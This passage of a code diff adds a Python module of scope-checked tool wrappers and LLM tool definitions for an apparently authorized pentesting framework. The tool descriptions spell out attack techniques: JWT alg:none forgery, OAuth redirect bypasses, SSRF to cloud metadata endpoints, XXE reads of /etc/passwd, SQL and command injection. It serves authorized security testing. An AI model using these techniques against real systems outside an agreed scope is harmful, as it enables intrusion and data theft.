@@ -1,0 +1,5429 @@
+"""
+Scope-checked tool wrappers + shared recon accumulator + evidence capture.
+
+Every tool is scope-checked at the wrapper level (deny-overrides-allow). Beyond
+the original recon binaries (subfinder/httpx/nmap/nuclei/ffuf/whatweb), this adds
+binary-free HTTP tooling that ports OLYMPUS/Yggdrasil capabilities: an HTTP probe
+that captures redacted evidence, Wayback archive gathering, body-validated
+content discovery, scope-aware traversal/IDOR probes, OpenAPI import, and the
+Round-Table rule-based playbook generator. Optional external binaries (katana,
+dalfox, sqlmap) degrade gracefully to a skip if not installed.
+"""
+import asyncio
+import json
+import os
+import re
+import shutil
+import tempfile
+import xml.etree.ElementTree as ET
+from dataclasses import dataclass, field
+from typing import Optional
+from urllib.parse import urlparse, urlunparse
+
+import authz_tool as authz
+import db
+import dns_recon
+import guidance as guidance_mod
+import surface as surface_mod
+import web_security as ws
+import xss_tool as xt
+from scope import ScopeEngine, PermissionLevel
+
+
+@dataclass
+class ToolResult:
+    tool: str
+    target: str
+    success: bool
+    output: str
+    findings: list = field(default_factory=list)
+    error: Optional[str] = None
+
+
+TOOL_PERMISSIONS = {
+    "run_subfinder": PermissionLevel.PASSIVE,
+    "run_crtsh": PermissionLevel.PASSIVE,
+    "run_wayback": PermissionLevel.PASSIVE,
+    "run_dns": PermissionLevel.PASSIVE,
+    "run_asn": PermissionLevel.PASSIVE,
+    "run_github_recon": PermissionLevel.PASSIVE,
+    "generate_playbook": PermissionLevel.PASSIVE,
+    "store_finding": PermissionLevel.PASSIVE,
+    "run_httpx": PermissionLevel.ACTIVE,
+    "run_cloud_probe": PermissionLevel.ACTIVE,
+    "run_whatweb": PermissionLevel.ACTIVE,
+    "run_fingerprint": PermissionLevel.ACTIVE,
+    "run_nmap": PermissionLevel.ACTIVE,
+    "run_nmap_vuln": PermissionLevel.INTRUSIVE,
+    "run_nuclei": PermissionLevel.ACTIVE,
+    "http_probe": PermissionLevel.ACTIVE,
+    "fetch_openapi": PermissionLevel.ACTIVE,
+    "run_katana": PermissionLevel.ACTIVE,
+    "check_takeover": PermissionLevel.ACTIVE,
+    "run_graphql": PermissionLevel.ACTIVE,
+    "run_jwt": PermissionLevel.ACTIVE,
+    "run_oauth": PermissionLevel.ACTIVE,
+    "run_xss": PermissionLevel.ACTIVE,
+    "run_dom_audit": PermissionLevel.ACTIVE,
+    "run_anomaly_scan": PermissionLevel.ACTIVE,
+    "run_js_review": PermissionLevel.ACTIVE,
+    "run_csrf": PermissionLevel.ACTIVE,
+    "run_ffuf": PermissionLevel.INTRUSIVE,
+    "run_content_discovery": PermissionLevel.INTRUSIVE,
+    "run_web_probes": PermissionLevel.INTRUSIVE,
+    "run_injection_probes": PermissionLevel.INTRUSIVE,
+    "run_bfla": PermissionLevel.INTRUSIVE,
+    "run_race": PermissionLevel.INTRUSIVE,
+    "run_ssrf": PermissionLevel.INTRUSIVE,
+    "run_deserialization": PermissionLevel.INTRUSIVE,
+    "run_exposure": PermissionLevel.INTRUSIVE,
+    "run_xxe": PermissionLevel.INTRUSIVE,
+    "run_sqli": PermissionLevel.INTRUSIVE,
+    "run_auth_sqli": PermissionLevel.INTRUSIVE,
+    "run_form_cmdi": PermissionLevel.INTRUSIVE,
+    "run_nosqli": PermissionLevel.INTRUSIVE,
+    "run_form_nosqli": PermissionLevel.INTRUSIVE,
+    "run_upload_test": PermissionLevel.INTRUSIVE,
+    "run_stored_xss": PermissionLevel.INTRUSIVE,
+    "run_jsonp": PermissionLevel.ACTIVE,
+    "run_param_mine": PermissionLevel.INTRUSIVE,
+    "run_cache_poison": PermissionLevel.INTRUSIVE,
+    "run_llm_probe": PermissionLevel.INTRUSIVE,
+    "run_cmdi": PermissionLevel.INTRUSIVE,
+    "run_zap": PermissionLevel.INTRUSIVE,
+    "run_dalfox": PermissionLevel.INTRUSIVE,
+    "run_sqlmap": PermissionLevel.INTRUSIVE,
+    # ── capability expansion (2026-07) ──
+    "run_dork_gen": PermissionLevel.PASSIVE,       # offline query generation only
+    "run_hash_id": PermissionLevel.PASSIVE,        # offline hash-type identification
+    "run_sourcemap": PermissionLevel.ACTIVE,       # fetches *.js.map from in-scope host
+    "run_metadata": PermissionLevel.ACTIVE,        # fetches a file, extracts EXIF/metadata
+    "run_hash_crack": PermissionLevel.INTRUSIVE,   # OFFLINE dictionary crack of a supplied hash (never live auth)
+    "run_ferox": PermissionLevel.INTRUSIVE,        # optional feroxbuster adapter
+    "run_dirsearch": PermissionLevel.INTRUSIVE,    # optional dirsearch adapter
+    "run_gobuster": PermissionLevel.INTRUSIVE,     # optional gobuster adapter
+    "run_nosqlmap": PermissionLevel.INTRUSIVE,     # optional NoSQLMap adapter
+    "run_dir_harvest": PermissionLevel.INTRUSIVE,  # browsable-dir file harvest + null-byte bypass
+    # ── LLM investigative action primitives ──
+    "http_read": PermissionLevel.ACTIVE,           # scope-guarded SAFE-method request (read atom)
+    "http_diff": PermissionLevel.ACTIVE,           # deterministic two-request differential (oracle substrate)
+    "http_request": PermissionLevel.INTRUSIVE,     # scope-guarded ANY-method request (write atom, gated)
+    "confirm_idor": PermissionLevel.ACTIVE,        # deterministic IDOR/BOLA oracle-helper (auto-confirms)
+    "enumerate_ids": PermissionLevel.INTRUSIVE,    # bounded object-id enumeration (declarative, gated)
+    "confirm_create_object_idor": PermissionLevel.INTRUSIVE,   # creates+deletes an owned object (bounded, cleaned up)
+    "acquire_session": PermissionLevel.ACTIVE,     # single authorized login → reusable named session (anti-brute-force capped)
+    "browser_navigate": PermissionLevel.ACTIVE,    # declarative headless-browser drive + client-state capture
+    "test_numeric_abuse": PermissionLevel.INTRUSIVE,  # business-logic numeric boundary probing (gated, never finalizes)
+    "mission_state": PermissionLevel.PASSIVE,      # read acquired identities/capabilities/chaining hints
+    "mission_intel": PermissionLevel.PASSIVE,      # read harvested target-intelligence candidates (fixtures)
+    "run_workflow": PermissionLevel.INTRUSIVE,     # execute a declarative technique-pack workflow (gated)
+    "list_workflows": PermissionLevel.PASSIVE,     # list reusable technique packs + required inputs
+    "benchmark_lab": PermissionLevel.ACTIVE,       # score coverage vs a known lab's completion oracle (separate module)
+}
+
+_UA = "Mozilla/5.0 (compatible; Apolaki/2.0; +authorized-testing)"
+# Session-destroying endpoints. Crawling or probing these on an AUTHENTICATED scan
+# logs the scanner out and silently kills all subsequent authenticated coverage, so
+# they never enter the surface.
+_SESSION_KILL_RE = re.compile(
+    r"(?:^|/)(?:logout|log-?out|signout|sign-?out|log_?off|deauth|disconnect)(?:[./?]|$)"
+    r"|[?&](?:action|do|op|mode)=(?:logout|signout|log-?out)", re.I)
+# Recursive/duplicated leak paths (e.g. /_debug/_debug/_debug from an endpoint that
+# accepts any trailing path). These are pure noise that floods the surface — reject
+# any URL where a leak segment repeats, so neither a crawl nor warm-start reseeds them.
+_RECURSIVE_LEAK_RE = re.compile(r"(?:/(?:_?debug|dump|export)\b).*(?:/(?:_?debug|dump|export)\b)", re.I)
+
+
+def _chrome_path():
+    """Locate a headless Chromium for the XSS execution pass (env override or the
+    Playwright browser bundle). Returns None if none is available."""
+    import glob
+    env = os.getenv("BBH_CHROME_PATH")
+    if env and os.path.exists(env):
+        return env
+    for pat in ("/opt/pw-browsers/chromium-*/chrome-linux/chrome",
+                "/opt/pw-browsers/chromium-*/chrome-linux64/chrome"):
+        hits = sorted(glob.glob(pat))
+        if hits:
+            return hits[-1]
+    return None
+
+
+# Cached result of the startup XSS-confirmer probe. None = not probed yet.
+# Presence of a chrome binary is NOT enough on slim images (missing shared libs);
+# the only honest signal is "a headless launch actually succeeds".
+_XSS_CONFIRM_OK = None
+
+
+async def probe_xss_confirm() -> bool:
+    """Actually launch headless Chromium and open about:blank. Caches + returns
+    the result so /health, /config, and the run banner can report truthfully
+    whether reflected XSS can be browser-CONFIRMED (vs. staying advisory leads)."""
+    global _XSS_CONFIRM_OK
+    chrome = _chrome_path()
+    if not chrome:
+        _XSS_CONFIRM_OK = False
+        return False
+
+    async def _launch():
+        from playwright.async_api import async_playwright
+        os.environ.setdefault("PLAYWRIGHT_SKIP_BROWSER_DOWNLOAD", "1")
+        async with async_playwright() as pw:
+            b = await pw.chromium.launch(headless=True, executable_path=chrome,
+                                         args=["--no-sandbox", "--disable-gpu", "--disable-dev-shm-usage"])
+            page = await b.new_page()
+            await page.goto("about:blank", timeout=5000)
+            await b.close()
+
+    try:
+        await asyncio.wait_for(_launch(), timeout=15)   # a hung launch never blocks startup
+        _XSS_CONFIRM_OK = True
+    except Exception:
+        _XSS_CONFIRM_OK = False
+    return _XSS_CONFIRM_OK
+
+
+def xss_confirm_status():
+    """Cached probe result: True (launchable), False (absent/broken), or None
+    (not yet probed)."""
+    return _XSS_CONFIRM_OK
+
+
+def _parse_sqlmap_proof(out: str) -> dict:
+    """Extract the injection proof from a sqlmap run so a confirmed SQLi carries
+    real evidence (parameter, place, techniques, payloads, back-end DBMS) instead
+    of an opaque log tail. Pure/text-only so it is unit-testable.
+
+    sqlmap prints a block like:
+        Parameter: id (GET)
+            Type: boolean-based blind
+            Title: AND boolean-based blind - WHERE or HAVING clause
+            Payload: id=1 AND 1234=1234
+            Type: time-based blind
+            ...
+        back-end DBMS: MySQL >= 5.0
+    """
+    text = out or ""
+    param = place = dbms = ""
+    types: list = []
+    payloads: list = []
+    for raw in text.splitlines():
+        s = raw.strip()
+        if s.startswith("Parameter:") and not param:
+            body = s.split("Parameter:", 1)[1].strip()
+            param = body                         # e.g. "id (GET)"
+            if "(" in body and body.endswith(")"):
+                place = body[body.rfind("(") + 1:-1].strip()
+        elif s.startswith("Type:"):
+            t = s.split("Type:", 1)[1].strip()
+            if t and t not in types:
+                types.append(t)
+        elif s.startswith("Payload:"):
+            p = s.split("Payload:", 1)[1].strip()
+            if p and p not in payloads:
+                payloads.append(p)
+        elif s.lower().startswith("back-end dbms:") and not dbms:
+            dbms = s.split(":", 1)[1].strip()
+    ev_parts = []
+    if param:
+        ev_parts.append(f"Injectable parameter: {param}")
+    if types:
+        ev_parts.append("Techniques confirmed: " + "; ".join(types))
+    if payloads:
+        ev_parts.append("Proof payload(s): " + " | ".join(payloads[:4]))
+    if dbms:
+        ev_parts.append(f"Back-end DBMS: {dbms}")
+    if not ev_parts:
+        # sqlmap said vulnerable but we couldn't parse the block — keep a tail so the
+        # finding is never proofless (it must carry evidence to count as confirmed).
+        ev_parts.append("sqlmap reported the target injectable; see log tail:\n" + text[-600:])
+    return {
+        "parameter": param, "place": place, "dbms": dbms,
+        "types": types, "payloads": payloads,
+        "evidence_text": "\n".join(ev_parts),
+    }
+
+# Anomaly signatures for run_anomaly_scan — verbose errors, stack traces, debug output,
+# and internal-path disclosure that a skilled tester would notice and chase. These are
+# advisory HUNT LEADS, never confirmations.
+_ANOMALY_RX = [
+    ("a stack trace / verbose error",
+     re.compile(r"Traceback \(most recent call|\bat [\w.$]+\([\w.]+\.(?:java|kt|scala):\d+\)|"
+                r"System\.\w+Exception|Fatal error:|Uncaught \w+Error|\bon line \d+\b|"
+                r"\.(?:php|rb|py|java|aspx?):\d+\b|ORA-\d{5}|SQLSTATE\[", re.I)),
+    ("debug / dev output",
+     re.compile(r"var_dump\(|print_r\(|phpinfo\(\)|\bwerkzeug\b|Whoops\\|DEBUG = True|"
+                r"django\.core|\bstack trace\b|__debug__", re.I)),
+    ("internal path / host disclosure",
+     re.compile(r"[A-Za-z]:\\\\(?:inetpub|xampp|wamp|www|Users)\\|/var/www/|/home/[\w.-]+/|"
+                r"/usr/local/(?:www|apache)|/opt/\w+/", re.I)),
+]
+# Response headers that leak stack/version/debug info (Server/X-Powered-By only when they
+# carry a version digit; the always-interesting ones are handled unconditionally).
+_LEAK_HEADERS = ("x-powered-by", "server", "x-aspnet-version", "x-aspnetmvc-version",
+                 "x-debug", "x-runtime", "x-generator")
+
+# High-value hidden-parameter names for run_param_mine (curated, not exhaustive; the
+# intensity dial widens how many are tested). Ordered by rough hit-likelihood.
+_PARAM_WORDS = [
+    "id", "page", "p", "q", "query", "search", "s", "keyword", "cat", "category", "filter",
+    "sort", "order", "limit", "offset", "start", "count", "user", "username", "uid", "user_id",
+    "account", "email", "name", "title", "product", "item", "pid", "sku", "code", "ref",
+    "token", "key", "api_key", "apikey", "auth", "session", "redirect", "redirect_uri", "url",
+    "uri", "next", "return", "returnurl", "callback", "continue", "dest", "destination", "file",
+    "filename", "path", "dir", "folder", "doc", "document", "view", "template", "tpl", "include",
+    "lang", "locale", "debug", "test", "admin", "preview", "mode", "action", "cmd", "exec",
+    "format", "type", "output", "json", "xml",
+]
+
+# ── Canonical tool definitions (Anthropic format) ────────────────
+CLAUDE_TOOLS = [
+    {"name": "run_subfinder",
+     "description": "PASSIVE: Enumerate subdomains via OSINT sources. Zero direct target contact.",
+     "input_schema": {"type": "object", "properties": {"domain": {"type": "string"}}, "required": ["domain"]}},
+    {"name": "run_crtsh",
+     "description": "PASSIVE: Certificate-transparency log enumeration. Zero direct target contact.",
+     "input_schema": {"type": "object", "properties": {"domain": {"type": "string"}}, "required": ["domain"]}},
+    {"name": "run_wayback",
+     "description": "PASSIVE: Gather historical URLs for a domain from the Wayback Machine (web.archive.org). Seeds the attack surface with old endpoints and parameters. No target contact.",
+     "input_schema": {"type": "object", "properties": {"domain": {"type": "string"}}, "required": ["domain"]}},
+    {"name": "run_dns",
+     "description": "PASSIVE: DNS intelligence via DNS-over-HTTPS — A/NS/MX/TXT/CAA records, SPF + DMARC policy (email-spoofing exposure), and vendor fingerprints from TXT. No target contact. Run on each in-scope root domain to enrich the playbook.",
+     "input_schema": {"type": "object", "properties": {"domain": {"type": "string"}}, "required": ["domain"]}},
+    {"name": "run_cloud_probe",
+     "description": ("ACTIVE (cloud): probe ONE discovered object-storage bucket URL (S3 / Azure Blob / GCS) for "
+                     "PUBLIC listing without credentials. Scope-gated, read-only GET. A public listing is a "
+                     "confirmed exposure finding. Use it on a candidate storage URL surfaced by crawl or by "
+                     "github cloud-name recon — not on the app root."),
+     "input_schema": {"type": "object", "properties": {"url": {"type": "string"}}, "required": ["url"]}},
+    {"name": "run_asn",
+     "description": ("PASSIVE: IP + ASN + BGP prefix (CIDR range) + AS/org name for a domain, via DNS-over-HTTPS "
+                     "and Team Cymru. Reveals the organization's dedicated IP range for scope expansion. No target "
+                     "contact."),
+     "input_schema": {"type": "object", "properties": {"domain": {"type": "string"}}, "required": ["domain"]}},
+    {"name": "run_github_recon",
+     "description": ("PASSIVE: Hunt for leaked secrets on PUBLIC GitHub. Queries GitHub's code-search API (never the "
+                     "target) with secret dorks against the org's domain/name and scans returned code fragments for "
+                     "hardcoded credentials (AWS/Google/Slack/Stripe keys, private keys, tokens, passwords). Uses the "
+                     "operator's own read-only PAT (BBH_GITHUB_TOKEN) only to lift the rate limit; skips cleanly if "
+                     "unset. Secret samples are redacted."),
+     "input_schema": {"type": "object", "properties": {
+         "domain": {"type": "string"},
+         "org": {"type": "string", "description": "Optional GitHub org / company name (defaults to the domain label)"},
+         "extra_terms": {"type": "array", "items": {"type": "string"}, "description": "Extra search terms (employee handles, product names)"}},
+         "required": ["domain"]}},
+    {"name": "run_fingerprint",
+     "description": ("ACTIVE: Native tech-stack fingerprint of one URL from response headers, cookies, and HTML/JS "
+                     "signatures — server/language/framework/CMS + versions. Binary-free. Flags precise version "
+                     "banners for CVE lookup and feeds the playbook with the detected stack."),
+     "input_schema": {"type": "object", "properties": {"url": {"type": "string"}}, "required": ["url"]}},
+    {"name": "check_takeover",
+     "description": "ACTIVE: Subdomain-takeover detection. Resolves CNAMEs for discovered subdomains and matches provider fingerprints (GitHub Pages, S3, Heroku, Fastly, Shopify, etc.) against the response. Pass 'subdomains' or it uses everything discovered so far.",
+     "input_schema": {"type": "object", "properties": {
+         "subdomains": {"type": "array", "items": {"type": "string"}}}, "required": []}},
+    {"name": "run_httpx",
+     "description": "ACTIVE: Probe hosts for live HTTP/HTTPS, status, title, tech stack.",
+     "input_schema": {"type": "object", "properties": {
+         "targets": {"type": "array", "items": {"type": "string"}},
+         "ports": {"type": "string", "default": "80,443,8080,8443,3000,8000,9000"}}, "required": ["targets"]}},
+    {"name": "http_probe",
+     "description": "ACTIVE: Fetch a single URL, capture the request/response as redacted evidence, return status/title/security-headers and extract in-scope links + parameters into the attack surface. Use this to enrich recon before generating a playbook.",
+     "input_schema": {"type": "object", "properties": {"url": {"type": "string"}}, "required": ["url"]}},
+    {"name": "run_whatweb",
+     "description": "ACTIVE: Web technology fingerprinting (CMS, frameworks, server versions).",
+     "input_schema": {"type": "object", "properties": {"target": {"type": "string"}}, "required": ["target"]}},
+    {"name": "run_nmap",
+     "description": "ACTIVE: Port scan + service/version detection.",
+     "input_schema": {"type": "object", "properties": {
+         "target": {"type": "string"}, "flags": {"type": "string", "default": "-sT -sV --top-ports 1000 -T3"}},
+         "required": ["target"]}},
+    {"name": "run_nmap_vuln",
+     "description": ("INTRUSIVE: Heavyweight nmap NSE vulnerability scan — the full `vuln` script category "
+                     "minus DoS, with -sV service/version detection. The script set is hard-coded (no --script "
+                     "injection). Network-vuln signals are version/behaviour-based, so every hit is a truth-first "
+                     "advisory LEAD, never a confirmed finding. Slow; run on primary in-scope hosts in Full mode."),
+     "input_schema": {"type": "object", "properties": {
+         "target": {"type": "string", "description": "Host or IP to NSE-vuln-scan"}},
+         "required": ["target"]}},
+    {"name": "run_nuclei",
+     "description": ("ACTIVE/INTRUSIVE: Template vuln scanner. Safe tags: tech,misconfig,exposed-panels,takeovers. "
+                     "Intrusive tags: cve,sqli,xss,rce. Start safe, escalate to cve only on confirmed targets."),
+     "input_schema": {"type": "object", "properties": {
+         "target": {"type": "string"}, "tags": {"type": "string"},
+         "severity": {"type": "string", "default": "low,medium,high,critical"}}, "required": ["target", "tags"]}},
+    {"name": "fetch_openapi",
+     "description": "ACTIVE: Fetch an OpenAPI/Swagger spec URL and import its endpoints (scope-safe: anchored to the base host) into the attack surface.",
+     "input_schema": {"type": "object", "properties": {"url": {"type": "string"}}, "required": ["url"]}},
+    {"name": "run_katana",
+     "description": "ACTIVE: Crawl a URL for in-scope links, forms, and JS endpoints (requires katana; skips gracefully if unavailable).",
+     "input_schema": {"type": "object", "properties": {"url": {"type": "string"}}, "required": ["url"]}},
+    {"name": "run_graphql",
+     "description": ("ACTIVE: Probe a GraphQL endpoint. Auto-discovers the endpoint (/graphql etc.), runs introspection "
+                     "to enumerate queries/mutations/subscriptions, and tests for common security gaps: introspection "
+                     "exposure, field-suggestion leaks, and request batching (brute-force amplification)."),
+     "input_schema": {"type": "object", "properties": {
+         "url": {"type": "string", "description": "A base URL or a suspected GraphQL endpoint"}}, "required": ["url"]}},
+    {"name": "run_jwt",
+     "description": ("ACTIVE: Analyze and attack a JWT (Bearer token). Decodes header/payload, then runs offline "
+                     "attacks: alg:none forge, HMAC weak-secret crack, and — if the secret cracks — forges an admin "
+                     "token. Optionally verifies a forged token against an in-scope endpoint (url + header_name)."),
+     "input_schema": {"type": "object", "properties": {
+         "token": {"type": "string", "description": "The JWT to analyze (three dot-separated base64url parts)"},
+         "url": {"type": "string", "description": "Optional in-scope endpoint to test forged tokens against"},
+         "header_name": {"type": "string", "default": "Authorization"},
+         "extra_secrets": {"type": "array", "items": {"type": "string"}, "description": "Optional extra secret guesses"}},
+         "required": ["token"]}},
+    {"name": "run_oauth",
+     "description": ("ACTIVE: OAuth/SSO security test on an authorization URL (one containing client_id/redirect_uri/"
+                     "response_type, e.g. /oauth/authorize?...). Tests redirect_uri validation with bypass variants "
+                     "(external host, subdomain suffix, @-userinfo, path-prefixed host, backslash, open-redirect "
+                     "chain) and confirms code/token theft if the server redirects to an attacker host; also checks "
+                     "missing-state CSRF and implicit-flow token-in-URL leakage. Non-destructive (authorization GETs "
+                     "only)."),
+     "input_schema": {"type": "object", "properties": {
+         "url": {"type": "string", "description": "An OAuth authorization URL with its query parameters"}}, "required": ["url"]}},
+    {"name": "run_csrf",
+     "description": ("ACTIVE: Scan a page for CSRF-vulnerable state-changing forms. Parses each form, checks for an "
+                     "anti-CSRF token, reads the session cookie's SameSite attribute, and flags token-less POST forms "
+                     "(graded by SameSite) and sensitive GET state-changing actions. Non-destructive — sends no "
+                     "state-changing requests."),
+     "input_schema": {"type": "object", "properties": {"url": {"type": "string"}}, "required": ["url"]}},
+    {"name": "run_js_review",
+     "description": ("ACTIVE: Static review (SAST-lite) of JavaScript / source. Fetches in-scope JS (or reviews "
+                     "pasted `code`) and flags hardcoded secrets/API keys, dangerous sinks (eval/innerHTML/exec/"
+                     "unserialize/pickle), weak crypto, and revealing developer comments — and mines endpoints/paths "
+                     "into the attack surface. Run after crawl/wayback to review discovered .js bundles."),
+     "input_schema": {"type": "object", "properties": {
+         "url": {"type": "string", "description": "A single JS/source URL"},
+         "urls": {"type": "array", "items": {"type": "string"}},
+         "code": {"type": "string", "description": "Paste source to review directly (no fetch)"}}, "required": []}},
+    {"name": "run_xss",
+     "description": ("ACTIVE: Cross-site scripting test on a URL. First does context-aware reflection analysis "
+                     "(finds where each parameter reflects — HTML/attribute/script/comment — and whether a breakout "
+                     "survives unescaped), then CONFIRMS execution in a real headless browser (alert fires). The "
+                     "browser pass also catches DOM-only XSS via the URL fragment. Pass a URL with query parameters."),
+     "input_schema": {"type": "object", "properties": {
+         "url": {"type": "string"},
+         "params": {"type": "array", "items": {"type": "string"}, "description": "Parameters to test (default: all in the URL)"}},
+         "required": ["url"]}},
+    {"name": "run_dom_audit",
+     "description": ("ACTIVE: Dynamic client-side DOM audit in a real headless browser. Injects unique canaries into "
+                     "DOM sources (location.hash / query params) and CONFIRMS DOM-based prototype pollution, DOM XSS, "
+                     "DOM open redirect, and client-side template injection (CSTI) by observing the actual sink firing. "
+                     "Turns the leads static JS review can only flag into confirmed findings. Pass an HTML page URL."),
+     "input_schema": {"type": "object", "properties": {"url": {"type": "string"}}, "required": ["url"]}},
+    {"name": "run_ffuf",
+     "description": "INTRUSIVE: Directory/endpoint fuzzing. Include FUZZ in the URL.",
+     "input_schema": {"type": "object", "properties": {
+         "url": {"type": "string"}, "wordlist": {"type": "string", "default": "/usr/share/wordlists/dirb/common.txt"},
+         "filter_codes": {"type": "string", "default": "404,403"}, "method": {"type": "string", "default": "GET"}},
+         "required": ["url"]}},
+    {"name": "run_content_discovery",
+     "description": "INTRUSIVE: Body-validated content discovery. Probes a curated + surface-derived wordlist against a base URL and only reports a path when its RESPONSE BODY matches the sensitive-content signature (defeats catch-all SPA 200s). Binary-free.",
+     "input_schema": {"type": "object", "properties": {
+         "base_url": {"type": "string"}, "max_paths": {"type": "integer", "default": 120}}, "required": ["base_url"]}},
+    {"name": "run_web_probes",
+     "description": ("INTRUSIVE: Scope-aware path-traversal + IDOR probing on a parameterized URL. Compares each probe "
+                     "response to a baseline and reports only anomalies (canary/passwd signatures, near-identical "
+                     "cross-object responses). Binary-free; captures evidence."),
+     "input_schema": {"type": "object", "properties": {
+         "url": {"type": "string", "description": "URL with query parameters, e.g. https://t/api?id=5&file=a.txt"},
+         "lab_mode": {"type": "boolean", "default": False}}, "required": ["url"]}},
+    {"name": "run_injection_probes",
+     "description": ("INTRUSIVE: Reflection-based probes on a URL — CORS misconfiguration (reflected Origin + "
+                     "credentials), open redirect, host-header injection, and SSTI ({{7*7}} -> 49). Binary-free; "
+                     "captures evidence and reports only confirmed reflections."),
+     "input_schema": {"type": "object", "properties": {"url": {"type": "string"}}, "required": ["url"]}},
+    {"name": "run_bfla",
+     "description": ("INTRUSIVE: Function-level authorization test (BFLA) + side-channel BOLA oracle. Sends multiple "
+                     "HTTP methods (GET/POST/PUT/PATCH; DELETE only if allow_delete=true) with the supplied token and "
+                     "flags 2xx on write methods or admin paths that the token should not reach. Also compares an "
+                     "existing vs nonexistent resource to detect an enumeration oracle. Provide a token that should "
+                     "NOT be authorized (a low-priv / other-user token)."),
+     "input_schema": {"type": "object", "properties": {
+         "url": {"type": "string"},
+         "headers": {"type": "object", "description": "Auth headers for the token under test (e.g. Authorization)"},
+         "allow_delete": {"type": "boolean", "default": False}}, "required": ["url"]}},
+    {"name": "run_race",
+     "description": ("INTRUSIVE: Race-condition (TOCTOU) test. Warms an HTTP/2 pool, parks N workers on a gate and "
+                     "releases them together (tight synchronization), then optionally reads a verify_url (a state "
+                     "endpoint like a balance/vote count) before and after — a state CHANGE is the confirmed race, "
+                     "not just repeated 200s. Point it at an action you are authorized to trigger; use a request that "
+                     "should be allowed once but not multiple times."),
+     "input_schema": {"type": "object", "properties": {
+         "method": {"type": "string", "default": "POST"}, "url": {"type": "string"},
+         "headers": {"type": "object"}, "body": {"type": "string"},
+         "count": {"type": "integer", "default": 20},
+         "rounds": {"type": "integer", "default": 3, "description": "Retry the burst N times; race success is luck-dependent"},
+         "verify_url": {"type": "string", "description": "In-scope GET endpoint whose response reflects state (balance/count) to confirm the race"},
+         "verify_headers": {"type": "object", "description": "Headers for the verify request (defaults to headers)"}},
+         "required": ["url"]}},
+    {"name": "run_ssrf",
+     "description": ("INTRUSIVE: Server-Side Request Forgery test on a parameterized URL. Three layers: (1) regular "
+                     "SSRF — points URL-ish parameters at cloud metadata endpoints (AWS/GCP/Azure/Alibaba/DO) and "
+                     "detects real metadata content in the response (not the echoed payload, so no false positives); "
+                     "(2) blind SSRF — an internal open-vs-closed port oracle (status/timing/connect differential); "
+                     "(3) optional OOB probe if a collaborator domain is configured. Also carries filter-bypass "
+                     "encodings (decimal/octal/hex/IPv6 of 127.0.0.1 and 169.254.169.254)."),
+     "input_schema": {"type": "object", "properties": {
+         "url": {"type": "string", "description": "URL with query parameters, e.g. https://t/fetch?url=x"},
+         "params": {"type": "array", "items": {"type": "string"}, "description": "Parameters to test (default: URL-ish ones, else all)"},
+         "open_port": {"type": "integer", "default": 80, "description": "A likely-OPEN internal port for the blind oracle"},
+         "closed_port": {"type": "integer", "default": 1, "description": "A likely-CLOSED internal port for the blind oracle"},
+         "oob_domain": {"type": "string", "description": "Optional collaborator domain for an out-of-band probe (e.g. xyz.oast.pro)"}},
+         "required": ["url"]}},
+    {"name": "run_deserialization",
+     "description": ("INTRUSIVE: Insecure-deserialization test. Detects serialized objects (PHP serialize(), Java "
+                     "ObjectInputStream / base64 rO0, Python pickle, .NET BinaryFormatter, Ruby Marshal) in query "
+                     "parameters and cookies, then CONFIRMS the sink non-destructively by sending a corrupted copy and "
+                     "watching for a deserialization exception in the response. Never sends gadget chains. Pass a URL; "
+                     "cookies are read from the session or the optional cookies map."),
+     "input_schema": {"type": "object", "properties": {
+         "url": {"type": "string"},
+         "cookies": {"type": "object", "description": "Optional name->value cookies to test (adds to session cookies)"},
+         "params": {"type": "array", "items": {"type": "string"}, "description": "Restrict to these query params (default: all)"}},
+         "required": ["url"]}},
+    {"name": "run_exposure",
+     "description": ("INTRUSIVE: Information-disclosure scan for exposed high-value files — .git/.svn directories, "
+                     ".env / wp-config backups / .aws credentials, phpinfo / server-status, .htpasswd, and DB dumps. "
+                     "Each hit is confirmed by a strong content signature (so a catch-all 200 page cannot false-"
+                     "positive); a readable .git yields a source-recoverable escalation."),
+     "input_schema": {"type": "object", "properties": {
+         "base_url": {"type": "string", "description": "Base URL, e.g. https://target/"}}, "required": ["base_url"]}},
+    {"name": "run_xxe",
+     "description": ("INTRUSIVE: XML External Entity test on an endpoint that accepts XML. Sends in-band file-read "
+                     "payloads (file:///etc/passwd etc.) and confirms when the file content is reflected; if a native "
+                     "OOB collaborator is configured (BBH_OOB_BASE), also sends a blind parameter-entity payload and "
+                     "confirms via the server-side callback. Pass a sample XML body to graft the payload onto the "
+                     "app's real schema."),
+     "input_schema": {"type": "object", "properties": {
+         "url": {"type": "string"},
+         "xml": {"type": "string", "description": "Optional sample XML body to mutate (matches the app's schema)"},
+         "content_type": {"type": "string", "default": "application/xml"}}, "required": ["url"]}},
+    {"name": "run_sqli",
+     "description": ("INTRUSIVE: Native SQL-injection test on a parameterized URL. Three baseline-confirmed oracles: "
+                     "error-based (injects a quote, detects a DBMS error + fingerprints MySQL/Postgres/MSSQL/Oracle/"
+                     "SQLite), boolean-blind (always-true vs always-false condition diff), and time-based blind "
+                     "(SLEEP/pg_sleep/WAITFOR with a sleep(0) control). Read-only payloads (no stacked writes). "
+                     "Complements run_sqlmap without needing the binary."),
+     "input_schema": {"type": "object", "properties": {
+         "url": {"type": "string", "description": "URL with query parameters, e.g. https://t/item?id=1"},
+         "params": {"type": "array", "items": {"type": "string"}, "description": "Params to test (default: all in the URL)"},
+         "delay": {"type": "integer", "default": 5, "description": "Seconds for the time-based sleep probe"}},
+         "required": ["url"]}},
+    {"name": "run_auth_sqli",
+     "description": ("INTRUSIVE: Auth-bypass SQL injection on a login endpoint via the POST/JSON request BODY "
+                     "(e.g. a JSON {email,password} login) — the class query-string SQLi probes cannot reach. "
+                     "Baselines with a benign credential, injects OR-based payloads into each credential field, and "
+                     "confirms a real bypass (a session/JWT token or 401->200 flip) or a DBMS error. Non-destructive: "
+                     "only submits login attempts."),
+     "input_schema": {"type": "object", "properties": {
+         "url": {"type": "string", "description": "Login endpoint, e.g. https://t/rest/user/login"},
+         "fields": {"type": "array", "items": {"type": "string"},
+                    "description": "Body field names (default: email/username + password)"}},
+         "required": ["url"]}},
+    {"name": "run_form_cmdi",
+     "description": ("INTRUSIVE: OS command injection on a captured HTML FORM via its POST body (e.g. a DVWA-style "
+                     "exec form POSTing `ip`) — the body-parameter class query-string cmdi cannot reach. Baselines the "
+                     "form, injects computed-output + time payloads into each field, reuses the cmdi oracles (an echoed "
+                     "payload cannot false-positive)."),
+     "input_schema": {"type": "object", "properties": {
+         "url": {"type": "string", "description": "A form action URL, or a page URL whose forms will be discovered"},
+         "fields": {"type": "array", "items": {"type": "string"},
